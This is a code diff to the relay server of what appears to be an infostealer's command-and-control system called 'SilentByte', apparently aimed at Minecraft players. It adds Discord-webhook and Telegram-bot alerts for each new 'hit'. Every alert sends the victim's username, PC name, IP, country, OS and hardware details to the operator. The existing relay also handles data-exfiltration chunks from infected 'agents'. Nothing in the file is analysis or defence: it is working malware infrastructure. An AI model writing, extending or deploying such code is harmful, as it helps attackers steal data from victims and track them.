@@ -54,6 +54,77 @@ function enc(s) {
   return encodeURIComponent(String(s));
 }
 
+let notifyConfig = { on: false, discord: '', tgToken: '', tgChat: '' };
+
+async function loadNotifyConfig() {
+  if (!PERSIST) return;
+  const raw = await ustash('get/sb:notify');
+  if (!raw) return;
+  try {
+    const c = JSON.parse(raw);
+    notifyConfig = {
+      on: Boolean(c.on),
+      discord: typeof c.discord === 'string' ? c.discord : '',
+      tgToken: typeof c.tgToken === 'string' ? c.tgToken : '',
+      tgChat: typeof c.tgChat === 'string' ? c.tgChat : ''
+    };
+  } catch (_) {}
+}
+
+async function saveNotifyConfig(c) {
+  notifyConfig = {
+    on: Boolean(c.on),
+    discord: typeof c.discord === 'string' ? c.discord : '',
+    tgToken: typeof c.tgToken === 'string' ? c.tgToken : '',
+    tgChat: typeof c.tgChat === 'string' ? c.tgChat : ''
+  };
+  if (PERSIST) await ustash('set/sb:notify/' + enc(JSON.stringify(notifyConfig)));
+}
+
+function hitText(msg) {
+  const p = msg.payload && typeof msg.payload === 'object' ? msg.payload : {};
+  const who = msg.from || 'unknown';
+  const mc = p.minecraft && typeof p.minecraft === 'object' ? p.minecraft : {};
+  const lines = [
+    'SilentByte Hit',
+    'User: ' + (mc.username || p.username || who),
+    'PC: ' + (p.pc_name || '-'),
+    'IP: ' + (p.ip || '-'),
+    'Country: ' + (p.country || '-'),
+    'OS: ' + (p.os_version || p.os || '-'),
+    'CPU: ' + (p.cpu || '-'),
+    'RAM: ' + (p.ram_gb != null ? p.ram_gb + ' GB' : '-'),
+    'Java: ' + (p.java || '-'),
+    'Type: ' + (p.type || '-'),
+    'Time: ' + (p.hit_time || new Date().toISOString())
+  ];
+  return lines.join('\n');
+}
+
+async function dispatchHit(msg) {
+  const cfg = notifyConfig;
+  if (!cfg.on) return;
+  const text = hitText(msg);
+  if (cfg.discord && /^https:\/\/discord\.com\/api\/webhooks\//.test(cfg.discord)) {
+    try {
+      await fetch(cfg.discord, {
+        method: 'POST',
+        headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({ content: '@everyone\n```' + text + '```' })
+      });
+    } catch (_) {}
+  }
+  if (cfg.tgToken && cfg.tgChat) {
+    try {
+      await fetch('https://api.telegram.org/bot' + cfg.tgToken + '/sendMessage', {
+        method: 'POST',
+        headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({ chat_id: cfg.tgChat, text: text })
+      });
+    } catch (_) {}
+  }
+}
+
 async function persistEvent(raw) {
   if (!PERSIST) return;
   await ustash('lpush/sb:events/' + enc(raw));
@@ -187,6 +258,13 @@ wss.on('connection', function (ws) {
     if (msg.type === 'panel_hello') {
       ws.role = 'panel';
       replayToPanel(ws);
+      sendRaw(ws, JSON.stringify({ id: 's-' + Math.random().toString(36).slice(2), from: 'relay', type: 'notify_config', payload: notifyConfig }));
+      return;
+    }
+
+    if (ws.role === 'panel' && msg.type === 'notify_config') {
+      saveNotifyConfig(msg.payload || {});
+      broadcastFrom('panel', raw, null, ws);
       return;
     }
 
@@ -200,6 +278,7 @@ wss.on('connection', function (ws) {
       if (msg.type === 'agent_hello') {
         pushBacklog(raw);
         persistEvent(raw);
+        dispatchHit(msg);
       } else if (msg.type === 'exfil_chunk') {
         onExfilChunk(msg, raw);
       } else {
@@ -240,6 +319,8 @@ wss.on('close', function () {
   clearInterval(heartbeat);
 });
 
-server.listen(PORT, '0.0.0.0', function () {
-  console.log('silentbyte relay listening on :' + PORT + (PERSIST ? ' [persistent]' : ' [ram]'));
+loadNotifyConfig().then(function () {
+  server.listen(PORT, '0.0.0.0', function () {
+    console.log('silentbyte relay listening on :' + PORT + (PERSIST ? ' [persistent]' : ' [ram]'));
+  });
 });
